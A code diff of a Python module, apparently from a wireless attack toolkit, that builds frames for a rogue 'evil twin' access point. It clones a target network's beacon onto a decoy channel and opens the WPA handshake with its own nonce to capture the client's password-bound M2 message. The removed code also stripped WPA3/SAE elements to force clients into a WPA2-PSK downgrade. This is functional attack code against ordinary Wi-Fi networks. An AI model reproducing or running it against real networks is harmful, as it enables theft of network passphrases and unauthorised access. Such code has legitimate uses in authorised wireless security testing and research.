@@ -1,38 +1,35 @@
 """AP-side 802.11 response builders for the FakeAP responder (802.11 spec, no I/O).
 
-``beacon_clone`` rewrites a captured beacon to a WPA2-only PSK twin (SAE stripped) on the decoy
-channel; ``auth_resp`` / ``assoc_resp`` / ``eapol_m1`` answer auth/assoc then open the 4-way with
+``beacon_clone`` builds the twin's beacon from a captured one; ``auth_resp`` / ``assoc_resp`` / ``eapol_m1`` answer auth/assoc then open the 4-way with
 our ANonce so the client's M2 (its MIC binds the real PSK) is captured.
 """
 import struct
 from dataclasses import dataclass
 from typing import Optional
 
-from wifit3.dot11.chan import is_dfs_channel, same_band
-from wifit3.dot11.ie import (
-    GENERIC_RSN_IE, ds_param_ie, ext_rates_ie, force_psk_akm,
-    iter_information_elements, rates_ie, ssid_ie,
-)
+from wifit3.dot11.chan import is_dfs_channel
+from wifit3.dot11.ie import ds_param_ie, ext_rates_ie, iter_information_elements, rates_ie, ssid_ie
 from wifit3.dot11.eapol import data_header, eapol_key, LLC_SNAP_EAPOL
 from wifit3.dot11.mac import BROADCAST_MAC, mac_header
-from wifit3.dot11.rsn import CIPHER_CCMP
+from wifit3.dot11.rsn import CIPHER_CCMP, parse_rsn_element
 
 _CAP_ESS_PRIVACY = 0x0011
 _BEACON_HEAD = 36               # 24B MAC header + 12B fixed (timestamp, interval, capability)
 _CAPABILITY_OFFSET = 34
+_ELEMID_SSID = 0x00
 _ELEMID_SUPP_RATES = 0x01
+_ELEMID_COUNTRY = 0x07
+_ELEMID_POWER_CONSTRAINT = 0x20
+_ELEMID_TPC_REPORT = 0x23
 _ELEMID_EXT_RATES = 0x32        # 50 Extended Supported Rates
-_ELEMID_DS = 0x03
 _ELEMID_RSN = 0x30
 _ELEMID_HT_OP = 0x3D           # 61 HT Operation (primary channel + secondary-channel offset)
 _ELEMID_VHT_OP = 0xC0          # 192 VHT Operation (channel width + center-frequency segments)
-_ELEMID_RSNXE = 0xF4            # RSN Extended Caps: SAE hash-to-element, MFP-required advert
 _ELEMID_HT_CAP = 0x2D           # 45 HT Capabilities
 _ELEMID_EXT = 0xFF
 _ELEMID_VENDOR = 0xDD
 _WMM_OUI_TYPE = b"\x00\x50\xf2\x02"
-_HT_CAP_40MHZ = 0x02            # HT Capabilities Info: Supported Channel Width Set
-_SAE_H2E_ONLY_SELECTOR = 0xFB   # 0x80 | BSS membership selector 123 (SAE hash-to-element only)
+_WPA_OUI_TYPE = b"\x00\x50\xf2\x01"
 _AID_FIELD_BITS = 0xC000        # 802.11: the AID field's two MSBs are set
 _ELEMID_RM_ENABLED_CAP = 0x46   # 70
 _ELEMID_VHT_CAP = 0xBF          # 191
@@ -166,77 +163,38 @@ def eapol_m1(bssid: bytes, client: bytes, anonce: bytes, replay: int = 1) -> byt
     return data_header(to_ds=False, bssid=bssid, client=client) + LLC_SNAP_EAPOL + payload
 
 
-def _ht_op_to_channel(elem: bytes, channel: int) -> bytes:
-    body = bytearray(elem[2:])
-    if len(body) >= 2:
-        body[0] = channel & 0xFF          # primary channel
-        body[1] &= ~0x07                  # clear secondary-offset (bits 0-1) + STA width (bit 2)
-    return elem[:2] + bytes(body)
-
-
-def _vht_op_to_20mhz(elem: bytes) -> bytes:
-    body = bytearray(elem[2:])
-    if len(body) >= 3:
-        body[0] = 0                       # channel width 0 = 20/40 MHz
-        body[1] = 0                       # center-freq seg 0
-        body[2] = 0                       # center-freq seg 1
-    return elem[:2] + bytes(body)
-
-
-def _ht_cap_to_20mhz(elem: bytes) -> bytes:
-    if len(elem) < 3:
-        return elem
-    return elem[:2] + bytes([elem[2] & ~_HT_CAP_40MHZ & 0xFF]) + elem[3:]
-
-
-def _without_sae_h2e_selector(elem: bytes) -> bytes:
-    rates = bytes(rate for rate in elem[2:] if rate != _SAE_H2E_ONLY_SELECTOR)
-    return bytes([elem[0], len(rates)]) + rates if rates else b""
-
-
-def _beacon_channel(tags: bytes) -> Optional[int]:
-    ht_op_primary = None
-    for tag_id, body, _elem in iter_information_elements(tags):
-        if tag_id == _ELEMID_DS and body:
-            return body[0]
-        if tag_id == _ELEMID_HT_OP and body and ht_op_primary is None:
-            ht_op_primary = body[0]
-    return ht_op_primary
-
-
-def beacon_clone(real_beacon: bytes, decoy_channel: int, bssid: Optional[bytes] = None) -> bytes:
-    """The target's beacon rewritten to a 20 MHz WPA2-PSK twin. ``bssid`` rewrites Addr2/Addr3.
-    Rates are the target's, or generic ones for ``decoy_channel`` when it is on the other band."""
+def beacon_clone(real_beacon: bytes, decoy_channel: int, bssid: Optional[bytes] = None, *,
+                 ssid: Optional[bytes] = None, tsf: Optional[int] = None) -> bytes:
+    """The twin of ``real_beacon`` on ``decoy_channel``, via ``build_beacon``. ``bssid``, ``ssid``
+    (b"" = hidden) and ``tsf`` default to the target's."""
     if len(real_beacon) < _BEACON_HEAD:
-        raise ValueError(f"beacon too short to rewrite: {len(real_beacon)} bytes")
-    head = bytearray(real_beacon[:_BEACON_HEAD])
-    head[22:24] = b"\x00\x00"
-    if bssid is not None:
-        head[10:16] = bssid          # Addr2 (SA)
-        head[16:22] = bssid          # Addr3 (BSSID)
-    tags = real_beacon[_BEACON_HEAD:]
-    real_channel = _beacon_channel(tags)
-    cross_band = real_channel is not None and not same_band(real_channel, decoy_channel)
-    has_ext_rates = any(tag_id == _ELEMID_EXT_RATES
-                        for tag_id, _body, _elem in iter_information_elements(tags))
-    kept = bytearray()
-    for tag_id, _body, elem in iter_information_elements(tags):
-        if tag_id == _ELEMID_SUPP_RATES and cross_band:
-            kept += rates_ie(decoy_channel) + (b"" if has_ext_rates else ext_rates_ie(decoy_channel))
-        elif tag_id == _ELEMID_EXT_RATES and cross_band:
-            kept += ext_rates_ie(decoy_channel)
-        elif tag_id in (_ELEMID_SUPP_RATES, _ELEMID_EXT_RATES):
-            kept += _without_sae_h2e_selector(elem)
-        elif tag_id == _ELEMID_HT_CAP:
-            kept += _ht_cap_to_20mhz(elem)
+        raise ValueError(f"beacon too short to clone: {len(real_beacon)} bytes")
+    target_ssid = b""
+    group_cipher = CIPHER_CCMP
+    country = b""
+    power_constraint = b""
+    tpc_report = b""
+    wpa = b""
+    for tag_id, body, elem in iter_information_elements(real_beacon, _BEACON_HEAD):
+        if tag_id == _ELEMID_SSID:
+            target_ssid = body
+        elif tag_id == _ELEMID_COUNTRY:
+            country = elem
+        elif tag_id == _ELEMID_POWER_CONSTRAINT:
+            power_constraint = elem
+        elif tag_id == _ELEMID_TPC_REPORT:
+            tpc_report = elem
         elif tag_id == _ELEMID_RSN:
-            kept += force_psk_akm(elem) or GENERIC_RSN_IE
-        elif tag_id == _ELEMID_DS:
-            kept += ds_param_ie(decoy_channel)
-        elif tag_id == _ELEMID_HT_OP:
-            kept += _ht_op_to_channel(elem, decoy_channel)
-        elif tag_id == _ELEMID_VHT_OP:
-            kept += _vht_op_to_20mhz(elem)
-        elif tag_id != _ELEMID_RSNXE:
-            kept += elem
-    return bytes(head) + bytes(kept)
+            rsn = parse_rsn_element(body)
+            if rsn is not None and rsn.group_cipher_suite is not None:
+                group_cipher = rsn.group_cipher_suite
+        elif tag_id == _ELEMID_VENDOR and body[:4] == _WPA_OUI_TYPE:
+            wpa = elem
+    bss = BssConfig(
+        bssid=real_beacon[16:22] if bssid is None else bssid,
+        ssid=target_ssid if ssid is None else ssid,
+        channel=decoy_channel, group_cipher=group_cipher, country=country,
+        power_constraint=power_constraint, tpc_report=tpc_report, wpa=wpa)
+    if tsf is None:
+        tsf = int.from_bytes(real_beacon[24:32], "little")
+    return build_beacon(bss, tsf)
